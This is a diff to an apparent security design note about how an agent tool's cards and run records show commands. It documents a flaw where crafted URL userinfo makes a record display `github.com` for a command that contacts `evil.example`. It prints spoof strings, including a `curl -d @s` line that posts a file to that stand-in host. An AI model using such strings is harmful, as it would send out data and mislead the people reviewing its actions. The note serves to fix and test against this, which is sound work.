@@ -203,7 +203,9 @@ The 7 router rows are `apple-events` and `shortcuts` (both outside S1-R1), `logi
 **#1012: a url's userinfo split by white space comes off a card's reason.** **Redesigned** (P3: no third round as drafted).
 - It isn't a command rule, and S1 makes the card matter more (plan `:419`).
 - The redesign hides a `scheme://` url's whole authority unless it parses as a plain host, instead of extending the host grammar.
+  - **Corrected (2026-12-01):** what shipped in #1042 has no host test. The userinfo up to the last `@` comes off, with `…` where the cut crossed white space (`card_purpose.shown_words`).
 - It comes with the unscrubbed `args_summary` its own body lists as a follow-up.
+  - **Corrected (2026-12-01):** it didn't. #1042 shipped the reason's redesign, and its `args_summary` scrub goes back to main; see Corrections, C1.
 
 ## 6. Re-estimate
 
@@ -247,7 +249,7 @@ In the plan's order: table → carried-over fixes only where needed → R5 → p
 
 **Total:**
 - 5–7 PRs: S1-R1 to S1-R7, with S1-R4 as none or one, and S1-R5 possibly folded into S1-R1. Every one gets a max review.
-- Besides these: #1012's redesign (1 PR, max review); the card that says what an outside command does (plan `:419`); and U2's revisit of the nine rows with the card recount.
+- Besides these: #1012's redesign (2 PRs, each with a max review: #1042, and C1's revert of `args_summary`); the card that says what an outside command does (plan `:419`); and U2's revisit of the nine rows with the card recount.
 - Holding sends at the proxy by destination (U1) is a later design, not counted here.
 
 ## Evidence
@@ -276,3 +278,31 @@ Not blocking this table; kept here so they aren't lost.
 5. **The count** is 5–7 PRs.
 6. **Allowed folders:** an allowed folder can't be or hold home (`CS:494`–`CS:501`). When S4b is wired, revisit `delete-outside` in any allowed folder.
 7. **U1's gap exists today** for readable spellings (`SECURITY.md:82`). With U1's condition, S1 adds nothing to it.
+
+## Corrections
+
+### C1 (2026-12-01): `args_summary` is not scrubbed in v0.1.66
+
+§5 said #1012's redesign "comes with the unscrubbed `args_summary`". It doesn't.
+
+- **What happened.**
+  - #1042 (merged at `e99f03612`) routed all five `tool_call` emit sites through `card_purpose.args_summary`.
+  - It passed `command`, `argv`, `code` and `script` as given and ran every other text value through `shown_words`.
+- **What's wrong with that.** A url heuristic on text that runs lets the writer pick the host the record shows. On `e99f03612`, each of these shows `https://github.com` for a command that contacts `evil.example`; on main before #1042, each read as typed:
+  - an MCP tool's own key: `{"cmd": "curl -d @s https://evil.example&&:x@github.com"}`;
+  - a nested one: `{"input": {"shell": ...}}`;
+  - `write_file`'s `content` holding the same `curl` line.
+  - A list of keys that run can't be complete, because file content and MCP arguments are open-ended.
+- **Decided (user, 2026-12-01):** `args_summary` goes back to main as a whole. Every value reads as given, and credentials in a tool's arguments show as they did before #1042: on the phone's progress line, in the Mac's replay and in the run log. A follow-up PR from main does this.
+- **What stays from #1042:**
+  - a card's free text (the reason, a machine's free-form name) still passes `shown_words`;
+  - the login and address in a machine's label are never cut.
+- **Not covered, still:**
+  - **The reason's one-word splice.** `upload to https://evil.example&&:x@github.com` shows `upload to https://github.com`. Main does the same word by word, and the reason is the model's own text.
+  - **A split userinfo in free text.** `https://user:pa ss ftp://x@host.example` shows `https://… ss ftp://host.example`.
+- **Follow-up item (not in v0.1.66's build list), over every value of a record:**
+  - A record never names a host the command doesn't contact.
+  - Credentials in a record are hidden.
+  - A command's record still names the host it runs against. Hiding the host behind `…` does not meet this.
+  - The scrub's cost stays linear in the text. Both failed attempts broke this or the first property: #1042's round-2 `shlex` pass was quadratic, about 7 s at 1 MB.
+  - It needs its own spoof corpus (the cases above, glued operators `&&`, `;`, `>`, `${IFS}`, quoted prose) and its own max review before any code.
